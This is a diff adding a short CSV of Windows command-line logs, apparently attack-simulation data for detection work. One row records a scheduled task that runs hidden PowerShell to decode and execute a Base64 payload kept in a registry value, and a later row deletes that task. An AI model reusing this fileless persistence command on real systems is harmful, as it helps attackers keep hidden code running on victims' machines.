@@ -1,0 +1,3 @@
+"_time",host,user,"command_line"
+"2018-08-20 10:09:44.000 UTC","FYODOR-L","AzureAD\FyodorMalteskesko","""C:\Windows\system32\schtasks.exe"" /Create /F /RU system /SC DAILY /ST 18:45 /TN Updater /TR ""C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe -NonI -W hidden -c \""IEX ([Text.Encoding]::UNICODE.GetString([Convert]::FromBase64String((gp HKLM:\Software\Microsoft\Network debug).debug)))\"""""
+"2018-08-20 10:16:54.000 UTC","FYODOR-L","AzureAD\FyodorMalteskesko","""C:\Windows\system32\schtasks.exe"" /Delete /TN Updater /F"
